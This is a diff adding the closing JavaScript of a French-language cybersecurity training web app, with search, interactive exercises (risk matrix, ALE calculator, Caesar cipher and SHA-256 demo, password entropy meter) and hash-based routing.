+function search(v){
+  const q=v.trim().toLowerCase();if(q.length<2){route();return}
+  const r=[];T.forEach(t=>t.L.forEach((x,i)=>{if((x.t+` `+strip(x.b)+` `+x.k).toLowerCase().includes(q))r.push([t,x,i])}));
+  const g=G.filter(([a,b])=>(a+` `+b).toLowerCase().includes(q));
+  app.innerHTML=`<section class="band"><div class="in" style="max-width:900px"><h1 style="font-size:32px">Résultats pour « ${esc(v.trim())} »</h1><p class="lead">${r.length} leçon${r.length>1?`s`:``}, ${g.length} entrée${g.length>1?`s`:``} du glossaire.</p>
+  <ol class="les">${r.map(([t,x,i])=>`<li><a href="#${lid(t,i)}"><span class="lv l${x.l}">${LV[x.l]}</span><strong>${esc(x.t)}</strong><small>${esc(t.n)}</small></a></li>`).join(``)}</ol>
+  ${g.length?`<dl class="glo">${g.map(([a,b])=>`<div><dt>${esc(a)}</dt><dd>${esc(b)}</dd></div>`).join(``)}</dl>`:``}
+  ${!r.length&&!g.length?`<p>Aucun résultat. Essayez NIS2, AES, phishing, SIEM...</p>`:``}</div></section>`;
+}
+
+/* ---------- exercices ---------- */
+const EX={
+match(el,x){
+  el.innerHTML=`<h3>${esc(x.t)}</h3><p class="note">${esc(x.i)}</p>${x.it.map((r,i)=>`<div class="mrow" data-a="${r[1]}"><span>${esc(r[0])}</span><select aria-label="Réponse ${i+1}"><option value="">Choisir...</option>${x.o.map((o,k)=>`<option value="${k}">${esc(o)}</option>`).join(``)}</select><span class="mk"></span></div>`).join(``)}<div class="row" style="margin-top:12px"><button class="btn mag" data-a="v">Vérifier</button><button class="btn alt" data-a="s">Afficher la correction</button></div><p class="res" aria-live="polite"></p>`;
+  const rows=[...el.querySelectorAll(`.mrow`)],mark=(r,g)=>{r.classList.toggle(`ok`,g);r.classList.toggle(`ko`,!g);r.querySelector(`.mk`).textContent=g?`✓`:`✗`};
+  el.querySelector(`[data-a=v]`).addEventListener(`click`,()=>{let ok=0;rows.forEach(r=>{const g=r.querySelector(`select`).value===r.dataset.a;mark(r,g);if(g)ok++});el.querySelector(`.res`).textContent=ok===rows.length?`Parfait : ${ok} sur ${rows.length}.`:`${ok} sur ${rows.length}. Corrigez les lignes en rouge.`});
+  el.querySelector(`[data-a=s]`).addEventListener(`click`,()=>{rows.forEach(r=>{r.querySelector(`select`).value=r.dataset.a;mark(r,true)});el.querySelector(`.res`).textContent=`Correction affichée.`});
+},
+risk(el,x){
+  const G2=[`Mineure`,`Significative`,`Grave`,`Critique`],V=[`Minime`,`Significative`,`Forte`,`Maximale`];
+  const lv=s=>s>=12?[`Risque élevé`,`À traiter en priorité, plan d'action validé par la direction.`,`var(--mag)`]:s>=6?[`Risque modéré`,`Réduire à moyen terme ; acceptation possible si justifiée.`,`var(--brown)`]:[`Risque faible`,`Acceptable, à surveiller lors des revues.`,`var(--sea)`];
+  el.innerHTML=`<h3>${esc(x.t)}</h3><p class="note">${esc(x.i)}</p><div class="two"><div class="pane"><label class="f">Gravité : <span id="gv"></span><input type="range" id="rg" min="1" max="4" value="4"></label><label class="f">Vraisemblance : <span id="vv"></span><input type="range" id="rv" min="1" max="4" value="3"></label><p class="kpi" id="rl"></p><p id="rt" style="margin:4px 0 0"></p></div><div class="pane"><div class="mx" id="mx"></div><p class="note" style="margin:0">Lignes : gravité. Colonnes : vraisemblance. Score = gravité × vraisemblance.</p></div></div>`;
+  const up=()=>{const g=+el.querySelector(`#rg`).value,v=+el.querySelector(`#rv`).value,[n,d]=lv(g*v);el.querySelector(`#gv`).textContent=`${g} (${G2[g-1]})`;el.querySelector(`#vv`).textContent=`${v} (${V[v-1]})`;el.querySelector(`#rl`).textContent=`${n} · ${g*v}/16`;el.querySelector(`#rt`).textContent=d;
+    let h=``;for(let r=4;r>=1;r--){h+=`<div class="ax">${r}</div>`;for(let c=1;c<=4;c++){const s=r*c,cur=r===g&&c===v;h+=`<div class="${cur?`cur`:``}" style="background:color-mix(in srgb,${lv(s)[2]} ${cur?85:40}%,var(--paper))">${s}</div>`}}el.querySelector(`#mx`).innerHTML=h};
+  el.querySelectorAll(`input`).forEach(i=>i.addEventListener(`input`,up));up();
+},
+ale(el,x){
+  const eur=v=>Math.round(v).toLocaleString(`fr-FR`)+` €`;
+  el.innerHTML=`<h3>${esc(x.t)}</h3><p class="note">${esc(x.i)}</p><div class="two"><div class="pane">
+  <label class="f">Valeur de l'actif (AV, €)<input type="number" id="av" value="200000" min="0" step="1000"></label>
+  <label class="f">Facteur d'exposition (EF, %)<input type="number" id="ef" value="25" min="0" max="100"></label>
+  <label class="f">Fréquence annuelle (ARO)<input type="number" id="aro" value="0.5" min="0" step="0.1"></label>
+  <label class="f">Coût annuel de la mesure (€)<input type="number" id="cm" value="10000" min="0" step="500"></label>
+  <label class="f">ARO après la mesure<input type="number" id="aro2" value="0.1" min="0" step="0.05"></label></div>
+  <div class="pane"><p class="note" style="margin:0">Perte unitaire (SLE = AV × EF)</p><p class="kpi" id="sle"></p><p class="note" style="margin:10px 0 0">Perte annuelle attendue (ALE = SLE × ARO)</p><p class="kpi" id="ale"></p><p class="note" style="margin:10px 0 0">ALE après la mesure</p><p class="kpi" id="ale2"></p><p id="vd" style="font-weight:700;margin:12px 0 0"></p></div></div>`;
+  const g=id=>Math.max(0,parseFloat(el.querySelector(`#`+id).value.replace(`,`,`.`))||0);
+  const up=()=>{const sle=g(`av`)*g(`ef`)/100,ale=sle*g(`aro`),ale2=sle*g(`aro2`),gain=ale-ale2-g(`cm`);el.querySelector(`#sle`).textContent=eur(sle);el.querySelector(`#ale`).textContent=eur(ale);el.querySelector(`#ale2`).textContent=eur(ale2);const vd=el.querySelector(`#vd`);vd.textContent=gain>=0?`Mesure rentable : gain net de ${eur(gain)} par an.`:`Mesure non rentable financièrement : perte nette de ${eur(-gain)} par an.`;vd.style.color=gain>=0?`var(--ok)`:`var(--bad)`};
+  el.querySelectorAll(`input`).forEach(i=>i.addEventListener(`input`,up));up();
+},
+crypto(el,x){
+  el.innerHTML=`<h3>${esc(x.t)}</h3><p class="note">${esc(x.i)}</p><div class="two"><div class="pane"><strong>Chiffre de César</strong><p class="note">Chaque lettre est décalée. Seulement 25 clés possibles : il se casse à la main.</p><input type="text" id="ct" value="Rendez-vous au datacenter a minuit" aria-label="Texte à chiffrer"><label class="f" style="margin-top:8px">Décalage : <span id="cv">3</span><input type="range" id="cs" min="1" max="25" value="3"></label><div class="out" id="co"></div></div><div class="pane"><strong>Empreinte SHA-256</strong><p class="note">Changez un seul caractère : toute l'empreinte change (effet avalanche).</p><input type="text" id="ht" value="Bonjour" aria-label="Texte à hacher"><div class="out" id="ho"></div></div></div>`;
+  const cz=()=>{const s=+el.querySelector(`#cs`).value;el.querySelector(`#cv`).textContent=s;el.querySelector(`#co`).textContent=el.querySelector(`#ct`).value.replace(/[a-z]/gi,c=>{const b=c<=`Z`?65:97;return String.fromCharCode((c.charCodeAt(0)-b+s)%26+b)})};
+  const hs=async()=>{const o=el.querySelector(`#ho`);try{const d=await crypto.subtle.digest(`SHA-256`,new TextEncoder().encode(el.querySelector(`#ht`).value));o.textContent=[...new Uint8Array(d)].map(b=>b.toString(16).padStart(2,`0`)).join(``)}catch(e){o.textContent=`Calcul indisponible dans ce navigateur.`}};
+  el.querySelector(`#ct`).addEventListener(`input`,cz);el.querySelector(`#cs`).addEventListener(`input`,cz);el.querySelector(`#ht`).addEventListener(`input`,hs);cz();hs();
+},
+pwd(el,x){
+  el.innerHTML=`<h3>${esc(x.t)}</h3><p class="note">${esc(x.i)}</p><div class="two"><div class="pane"><input type="text" id="pw" value="cheval-agrafe-batterie-correct" autocomplete="off" spellcheck="false" aria-label="Mot de passe d'exemple"><div class="meter" style="height:12px;margin-top:14px"><i id="pm"></i></div><p class="kpi" id="pb" style="margin-top:12px"></p><p id="pt" style="margin:4px 0 0"></p></div><div class="pane"><strong>Comment c'est calculé</strong><p class="note" style="margin-top:6px">Entropie = longueur × log2(taille de l'alphabet utilisé). Le temps suppose 10 milliards d'essais par seconde contre un hachage rapide. Un mot du dictionnaire ou une information personnelle se casse bien plus vite. Visez au moins 80 bits avec une phrase de passe de mots aléatoires.</p></div></div>`;
+  const up=()=>{const p=el.querySelector(`#pw`).value;let n=0;if(/[a-z]/.test(p))n+=26;if(/[A-Z]/.test(p))n+=26;if(/[0-9]/.test(p))n+=10;if(/[^a-zA-Z0-9]/.test(p))n+=33;const b=p.length&&n?Math.round(p.length*Math.log2(n)):0;
+    const sec=Math.pow(2,b)/2/1e10,u=[[3.15e16,`milliards d'années`],[3.15e7,`ans`],[86400,`jours`],[3600,`heures`],[60,`minutes`],[1,`secondes`]].find(([d])=>sec>=d);
+    el.querySelector(`#pb`).textContent=`${b} bits`;const m=el.querySelector(`#pm`);m.style.width=Math.min(100,b/1.28)+`%`;m.style.background=b>=80?`var(--ok)`:b>=50?`var(--brown)`:`var(--bad)`;
+    el.querySelector(`#pt`).textContent=b===0?`Saisissez un exemple.`:(u?`Force brute : environ ${sec/u[0]>=1000?`plus de 1 000`:Math.round(sec/u[0])} ${u[1]}.`:`Cassé instantanément.`)+(b<50?` Trop faible.`:b<80?` Moyen.`:` Robuste face à la force brute.`)};
+  el.querySelector(`#pw`).addEventListener(`input`,up);up();
+}};
+
+/* ---------- routage ---------- */
+let kb=null;
+function route(){
+  kb=null;const h=decodeURIComponent(location.hash.slice(1))||`accueil`;let cur=``,m;
+  if(h===`glossaire`){cur=`glossaire`;glossary()}
+  else if(m=h.match(/^examen-([a-z0-9-]+)$/)){const c=C.find(x=>x.id===m[1]);if(c){if(!Z||Z.kind!==`exam`||Z.id!==c.id||Z.i>=Z.qs.length)startExam(c);quiz()}else home()}
+  else if(m=h.match(/^([a-z0-9]+)-quiz$/)){const t=byId[m[1]];if(t){cur=t.id;if(!Z||Z.kind!==`theme`||Z.id!==t.id||Z.i>=Z.qs.length)startTheme(t);quiz()}else home()}
+  else if(m=h.match(/^([a-z0-9]+)-l(\d+)$/)){const t=byId[m[1]],i=+m[2]-1;if(t&&t.L[i]){cur=t.id;lesson(t,i)}else home()}
+  else if(byId[h]){cur=h;theme(byId[h])}
+  else{cur=`accueil`;home()}
+  chrome(cur);window.scrollTo(0,0);
+}
+app.addEventListener(`click`,e=>{
+  const c=e.target.closest(`[data-cert]`);if(c){S.cert=c.dataset.cert;save();home();return}
+  const l=e.target.closest(`[data-l]`);if(l&&l.classList.contains(`chip`)){lvl=+l.dataset.l;theme(byId[location.hash.slice(1)]);return}
+});
+document.addEventListener(`keydown`,e=>{if(kb)kb(e)});
+$(`#q`).addEventListener(`input`,e=>{const v=e.target.value;if(v.trim().length>=2){search(v);chrome(``)}else route()});
+window.addEventListener(`hashchange`,()=>{$(`#q`).value=``;route()});
+route();
+}
+</script>
+</body>
+</html>
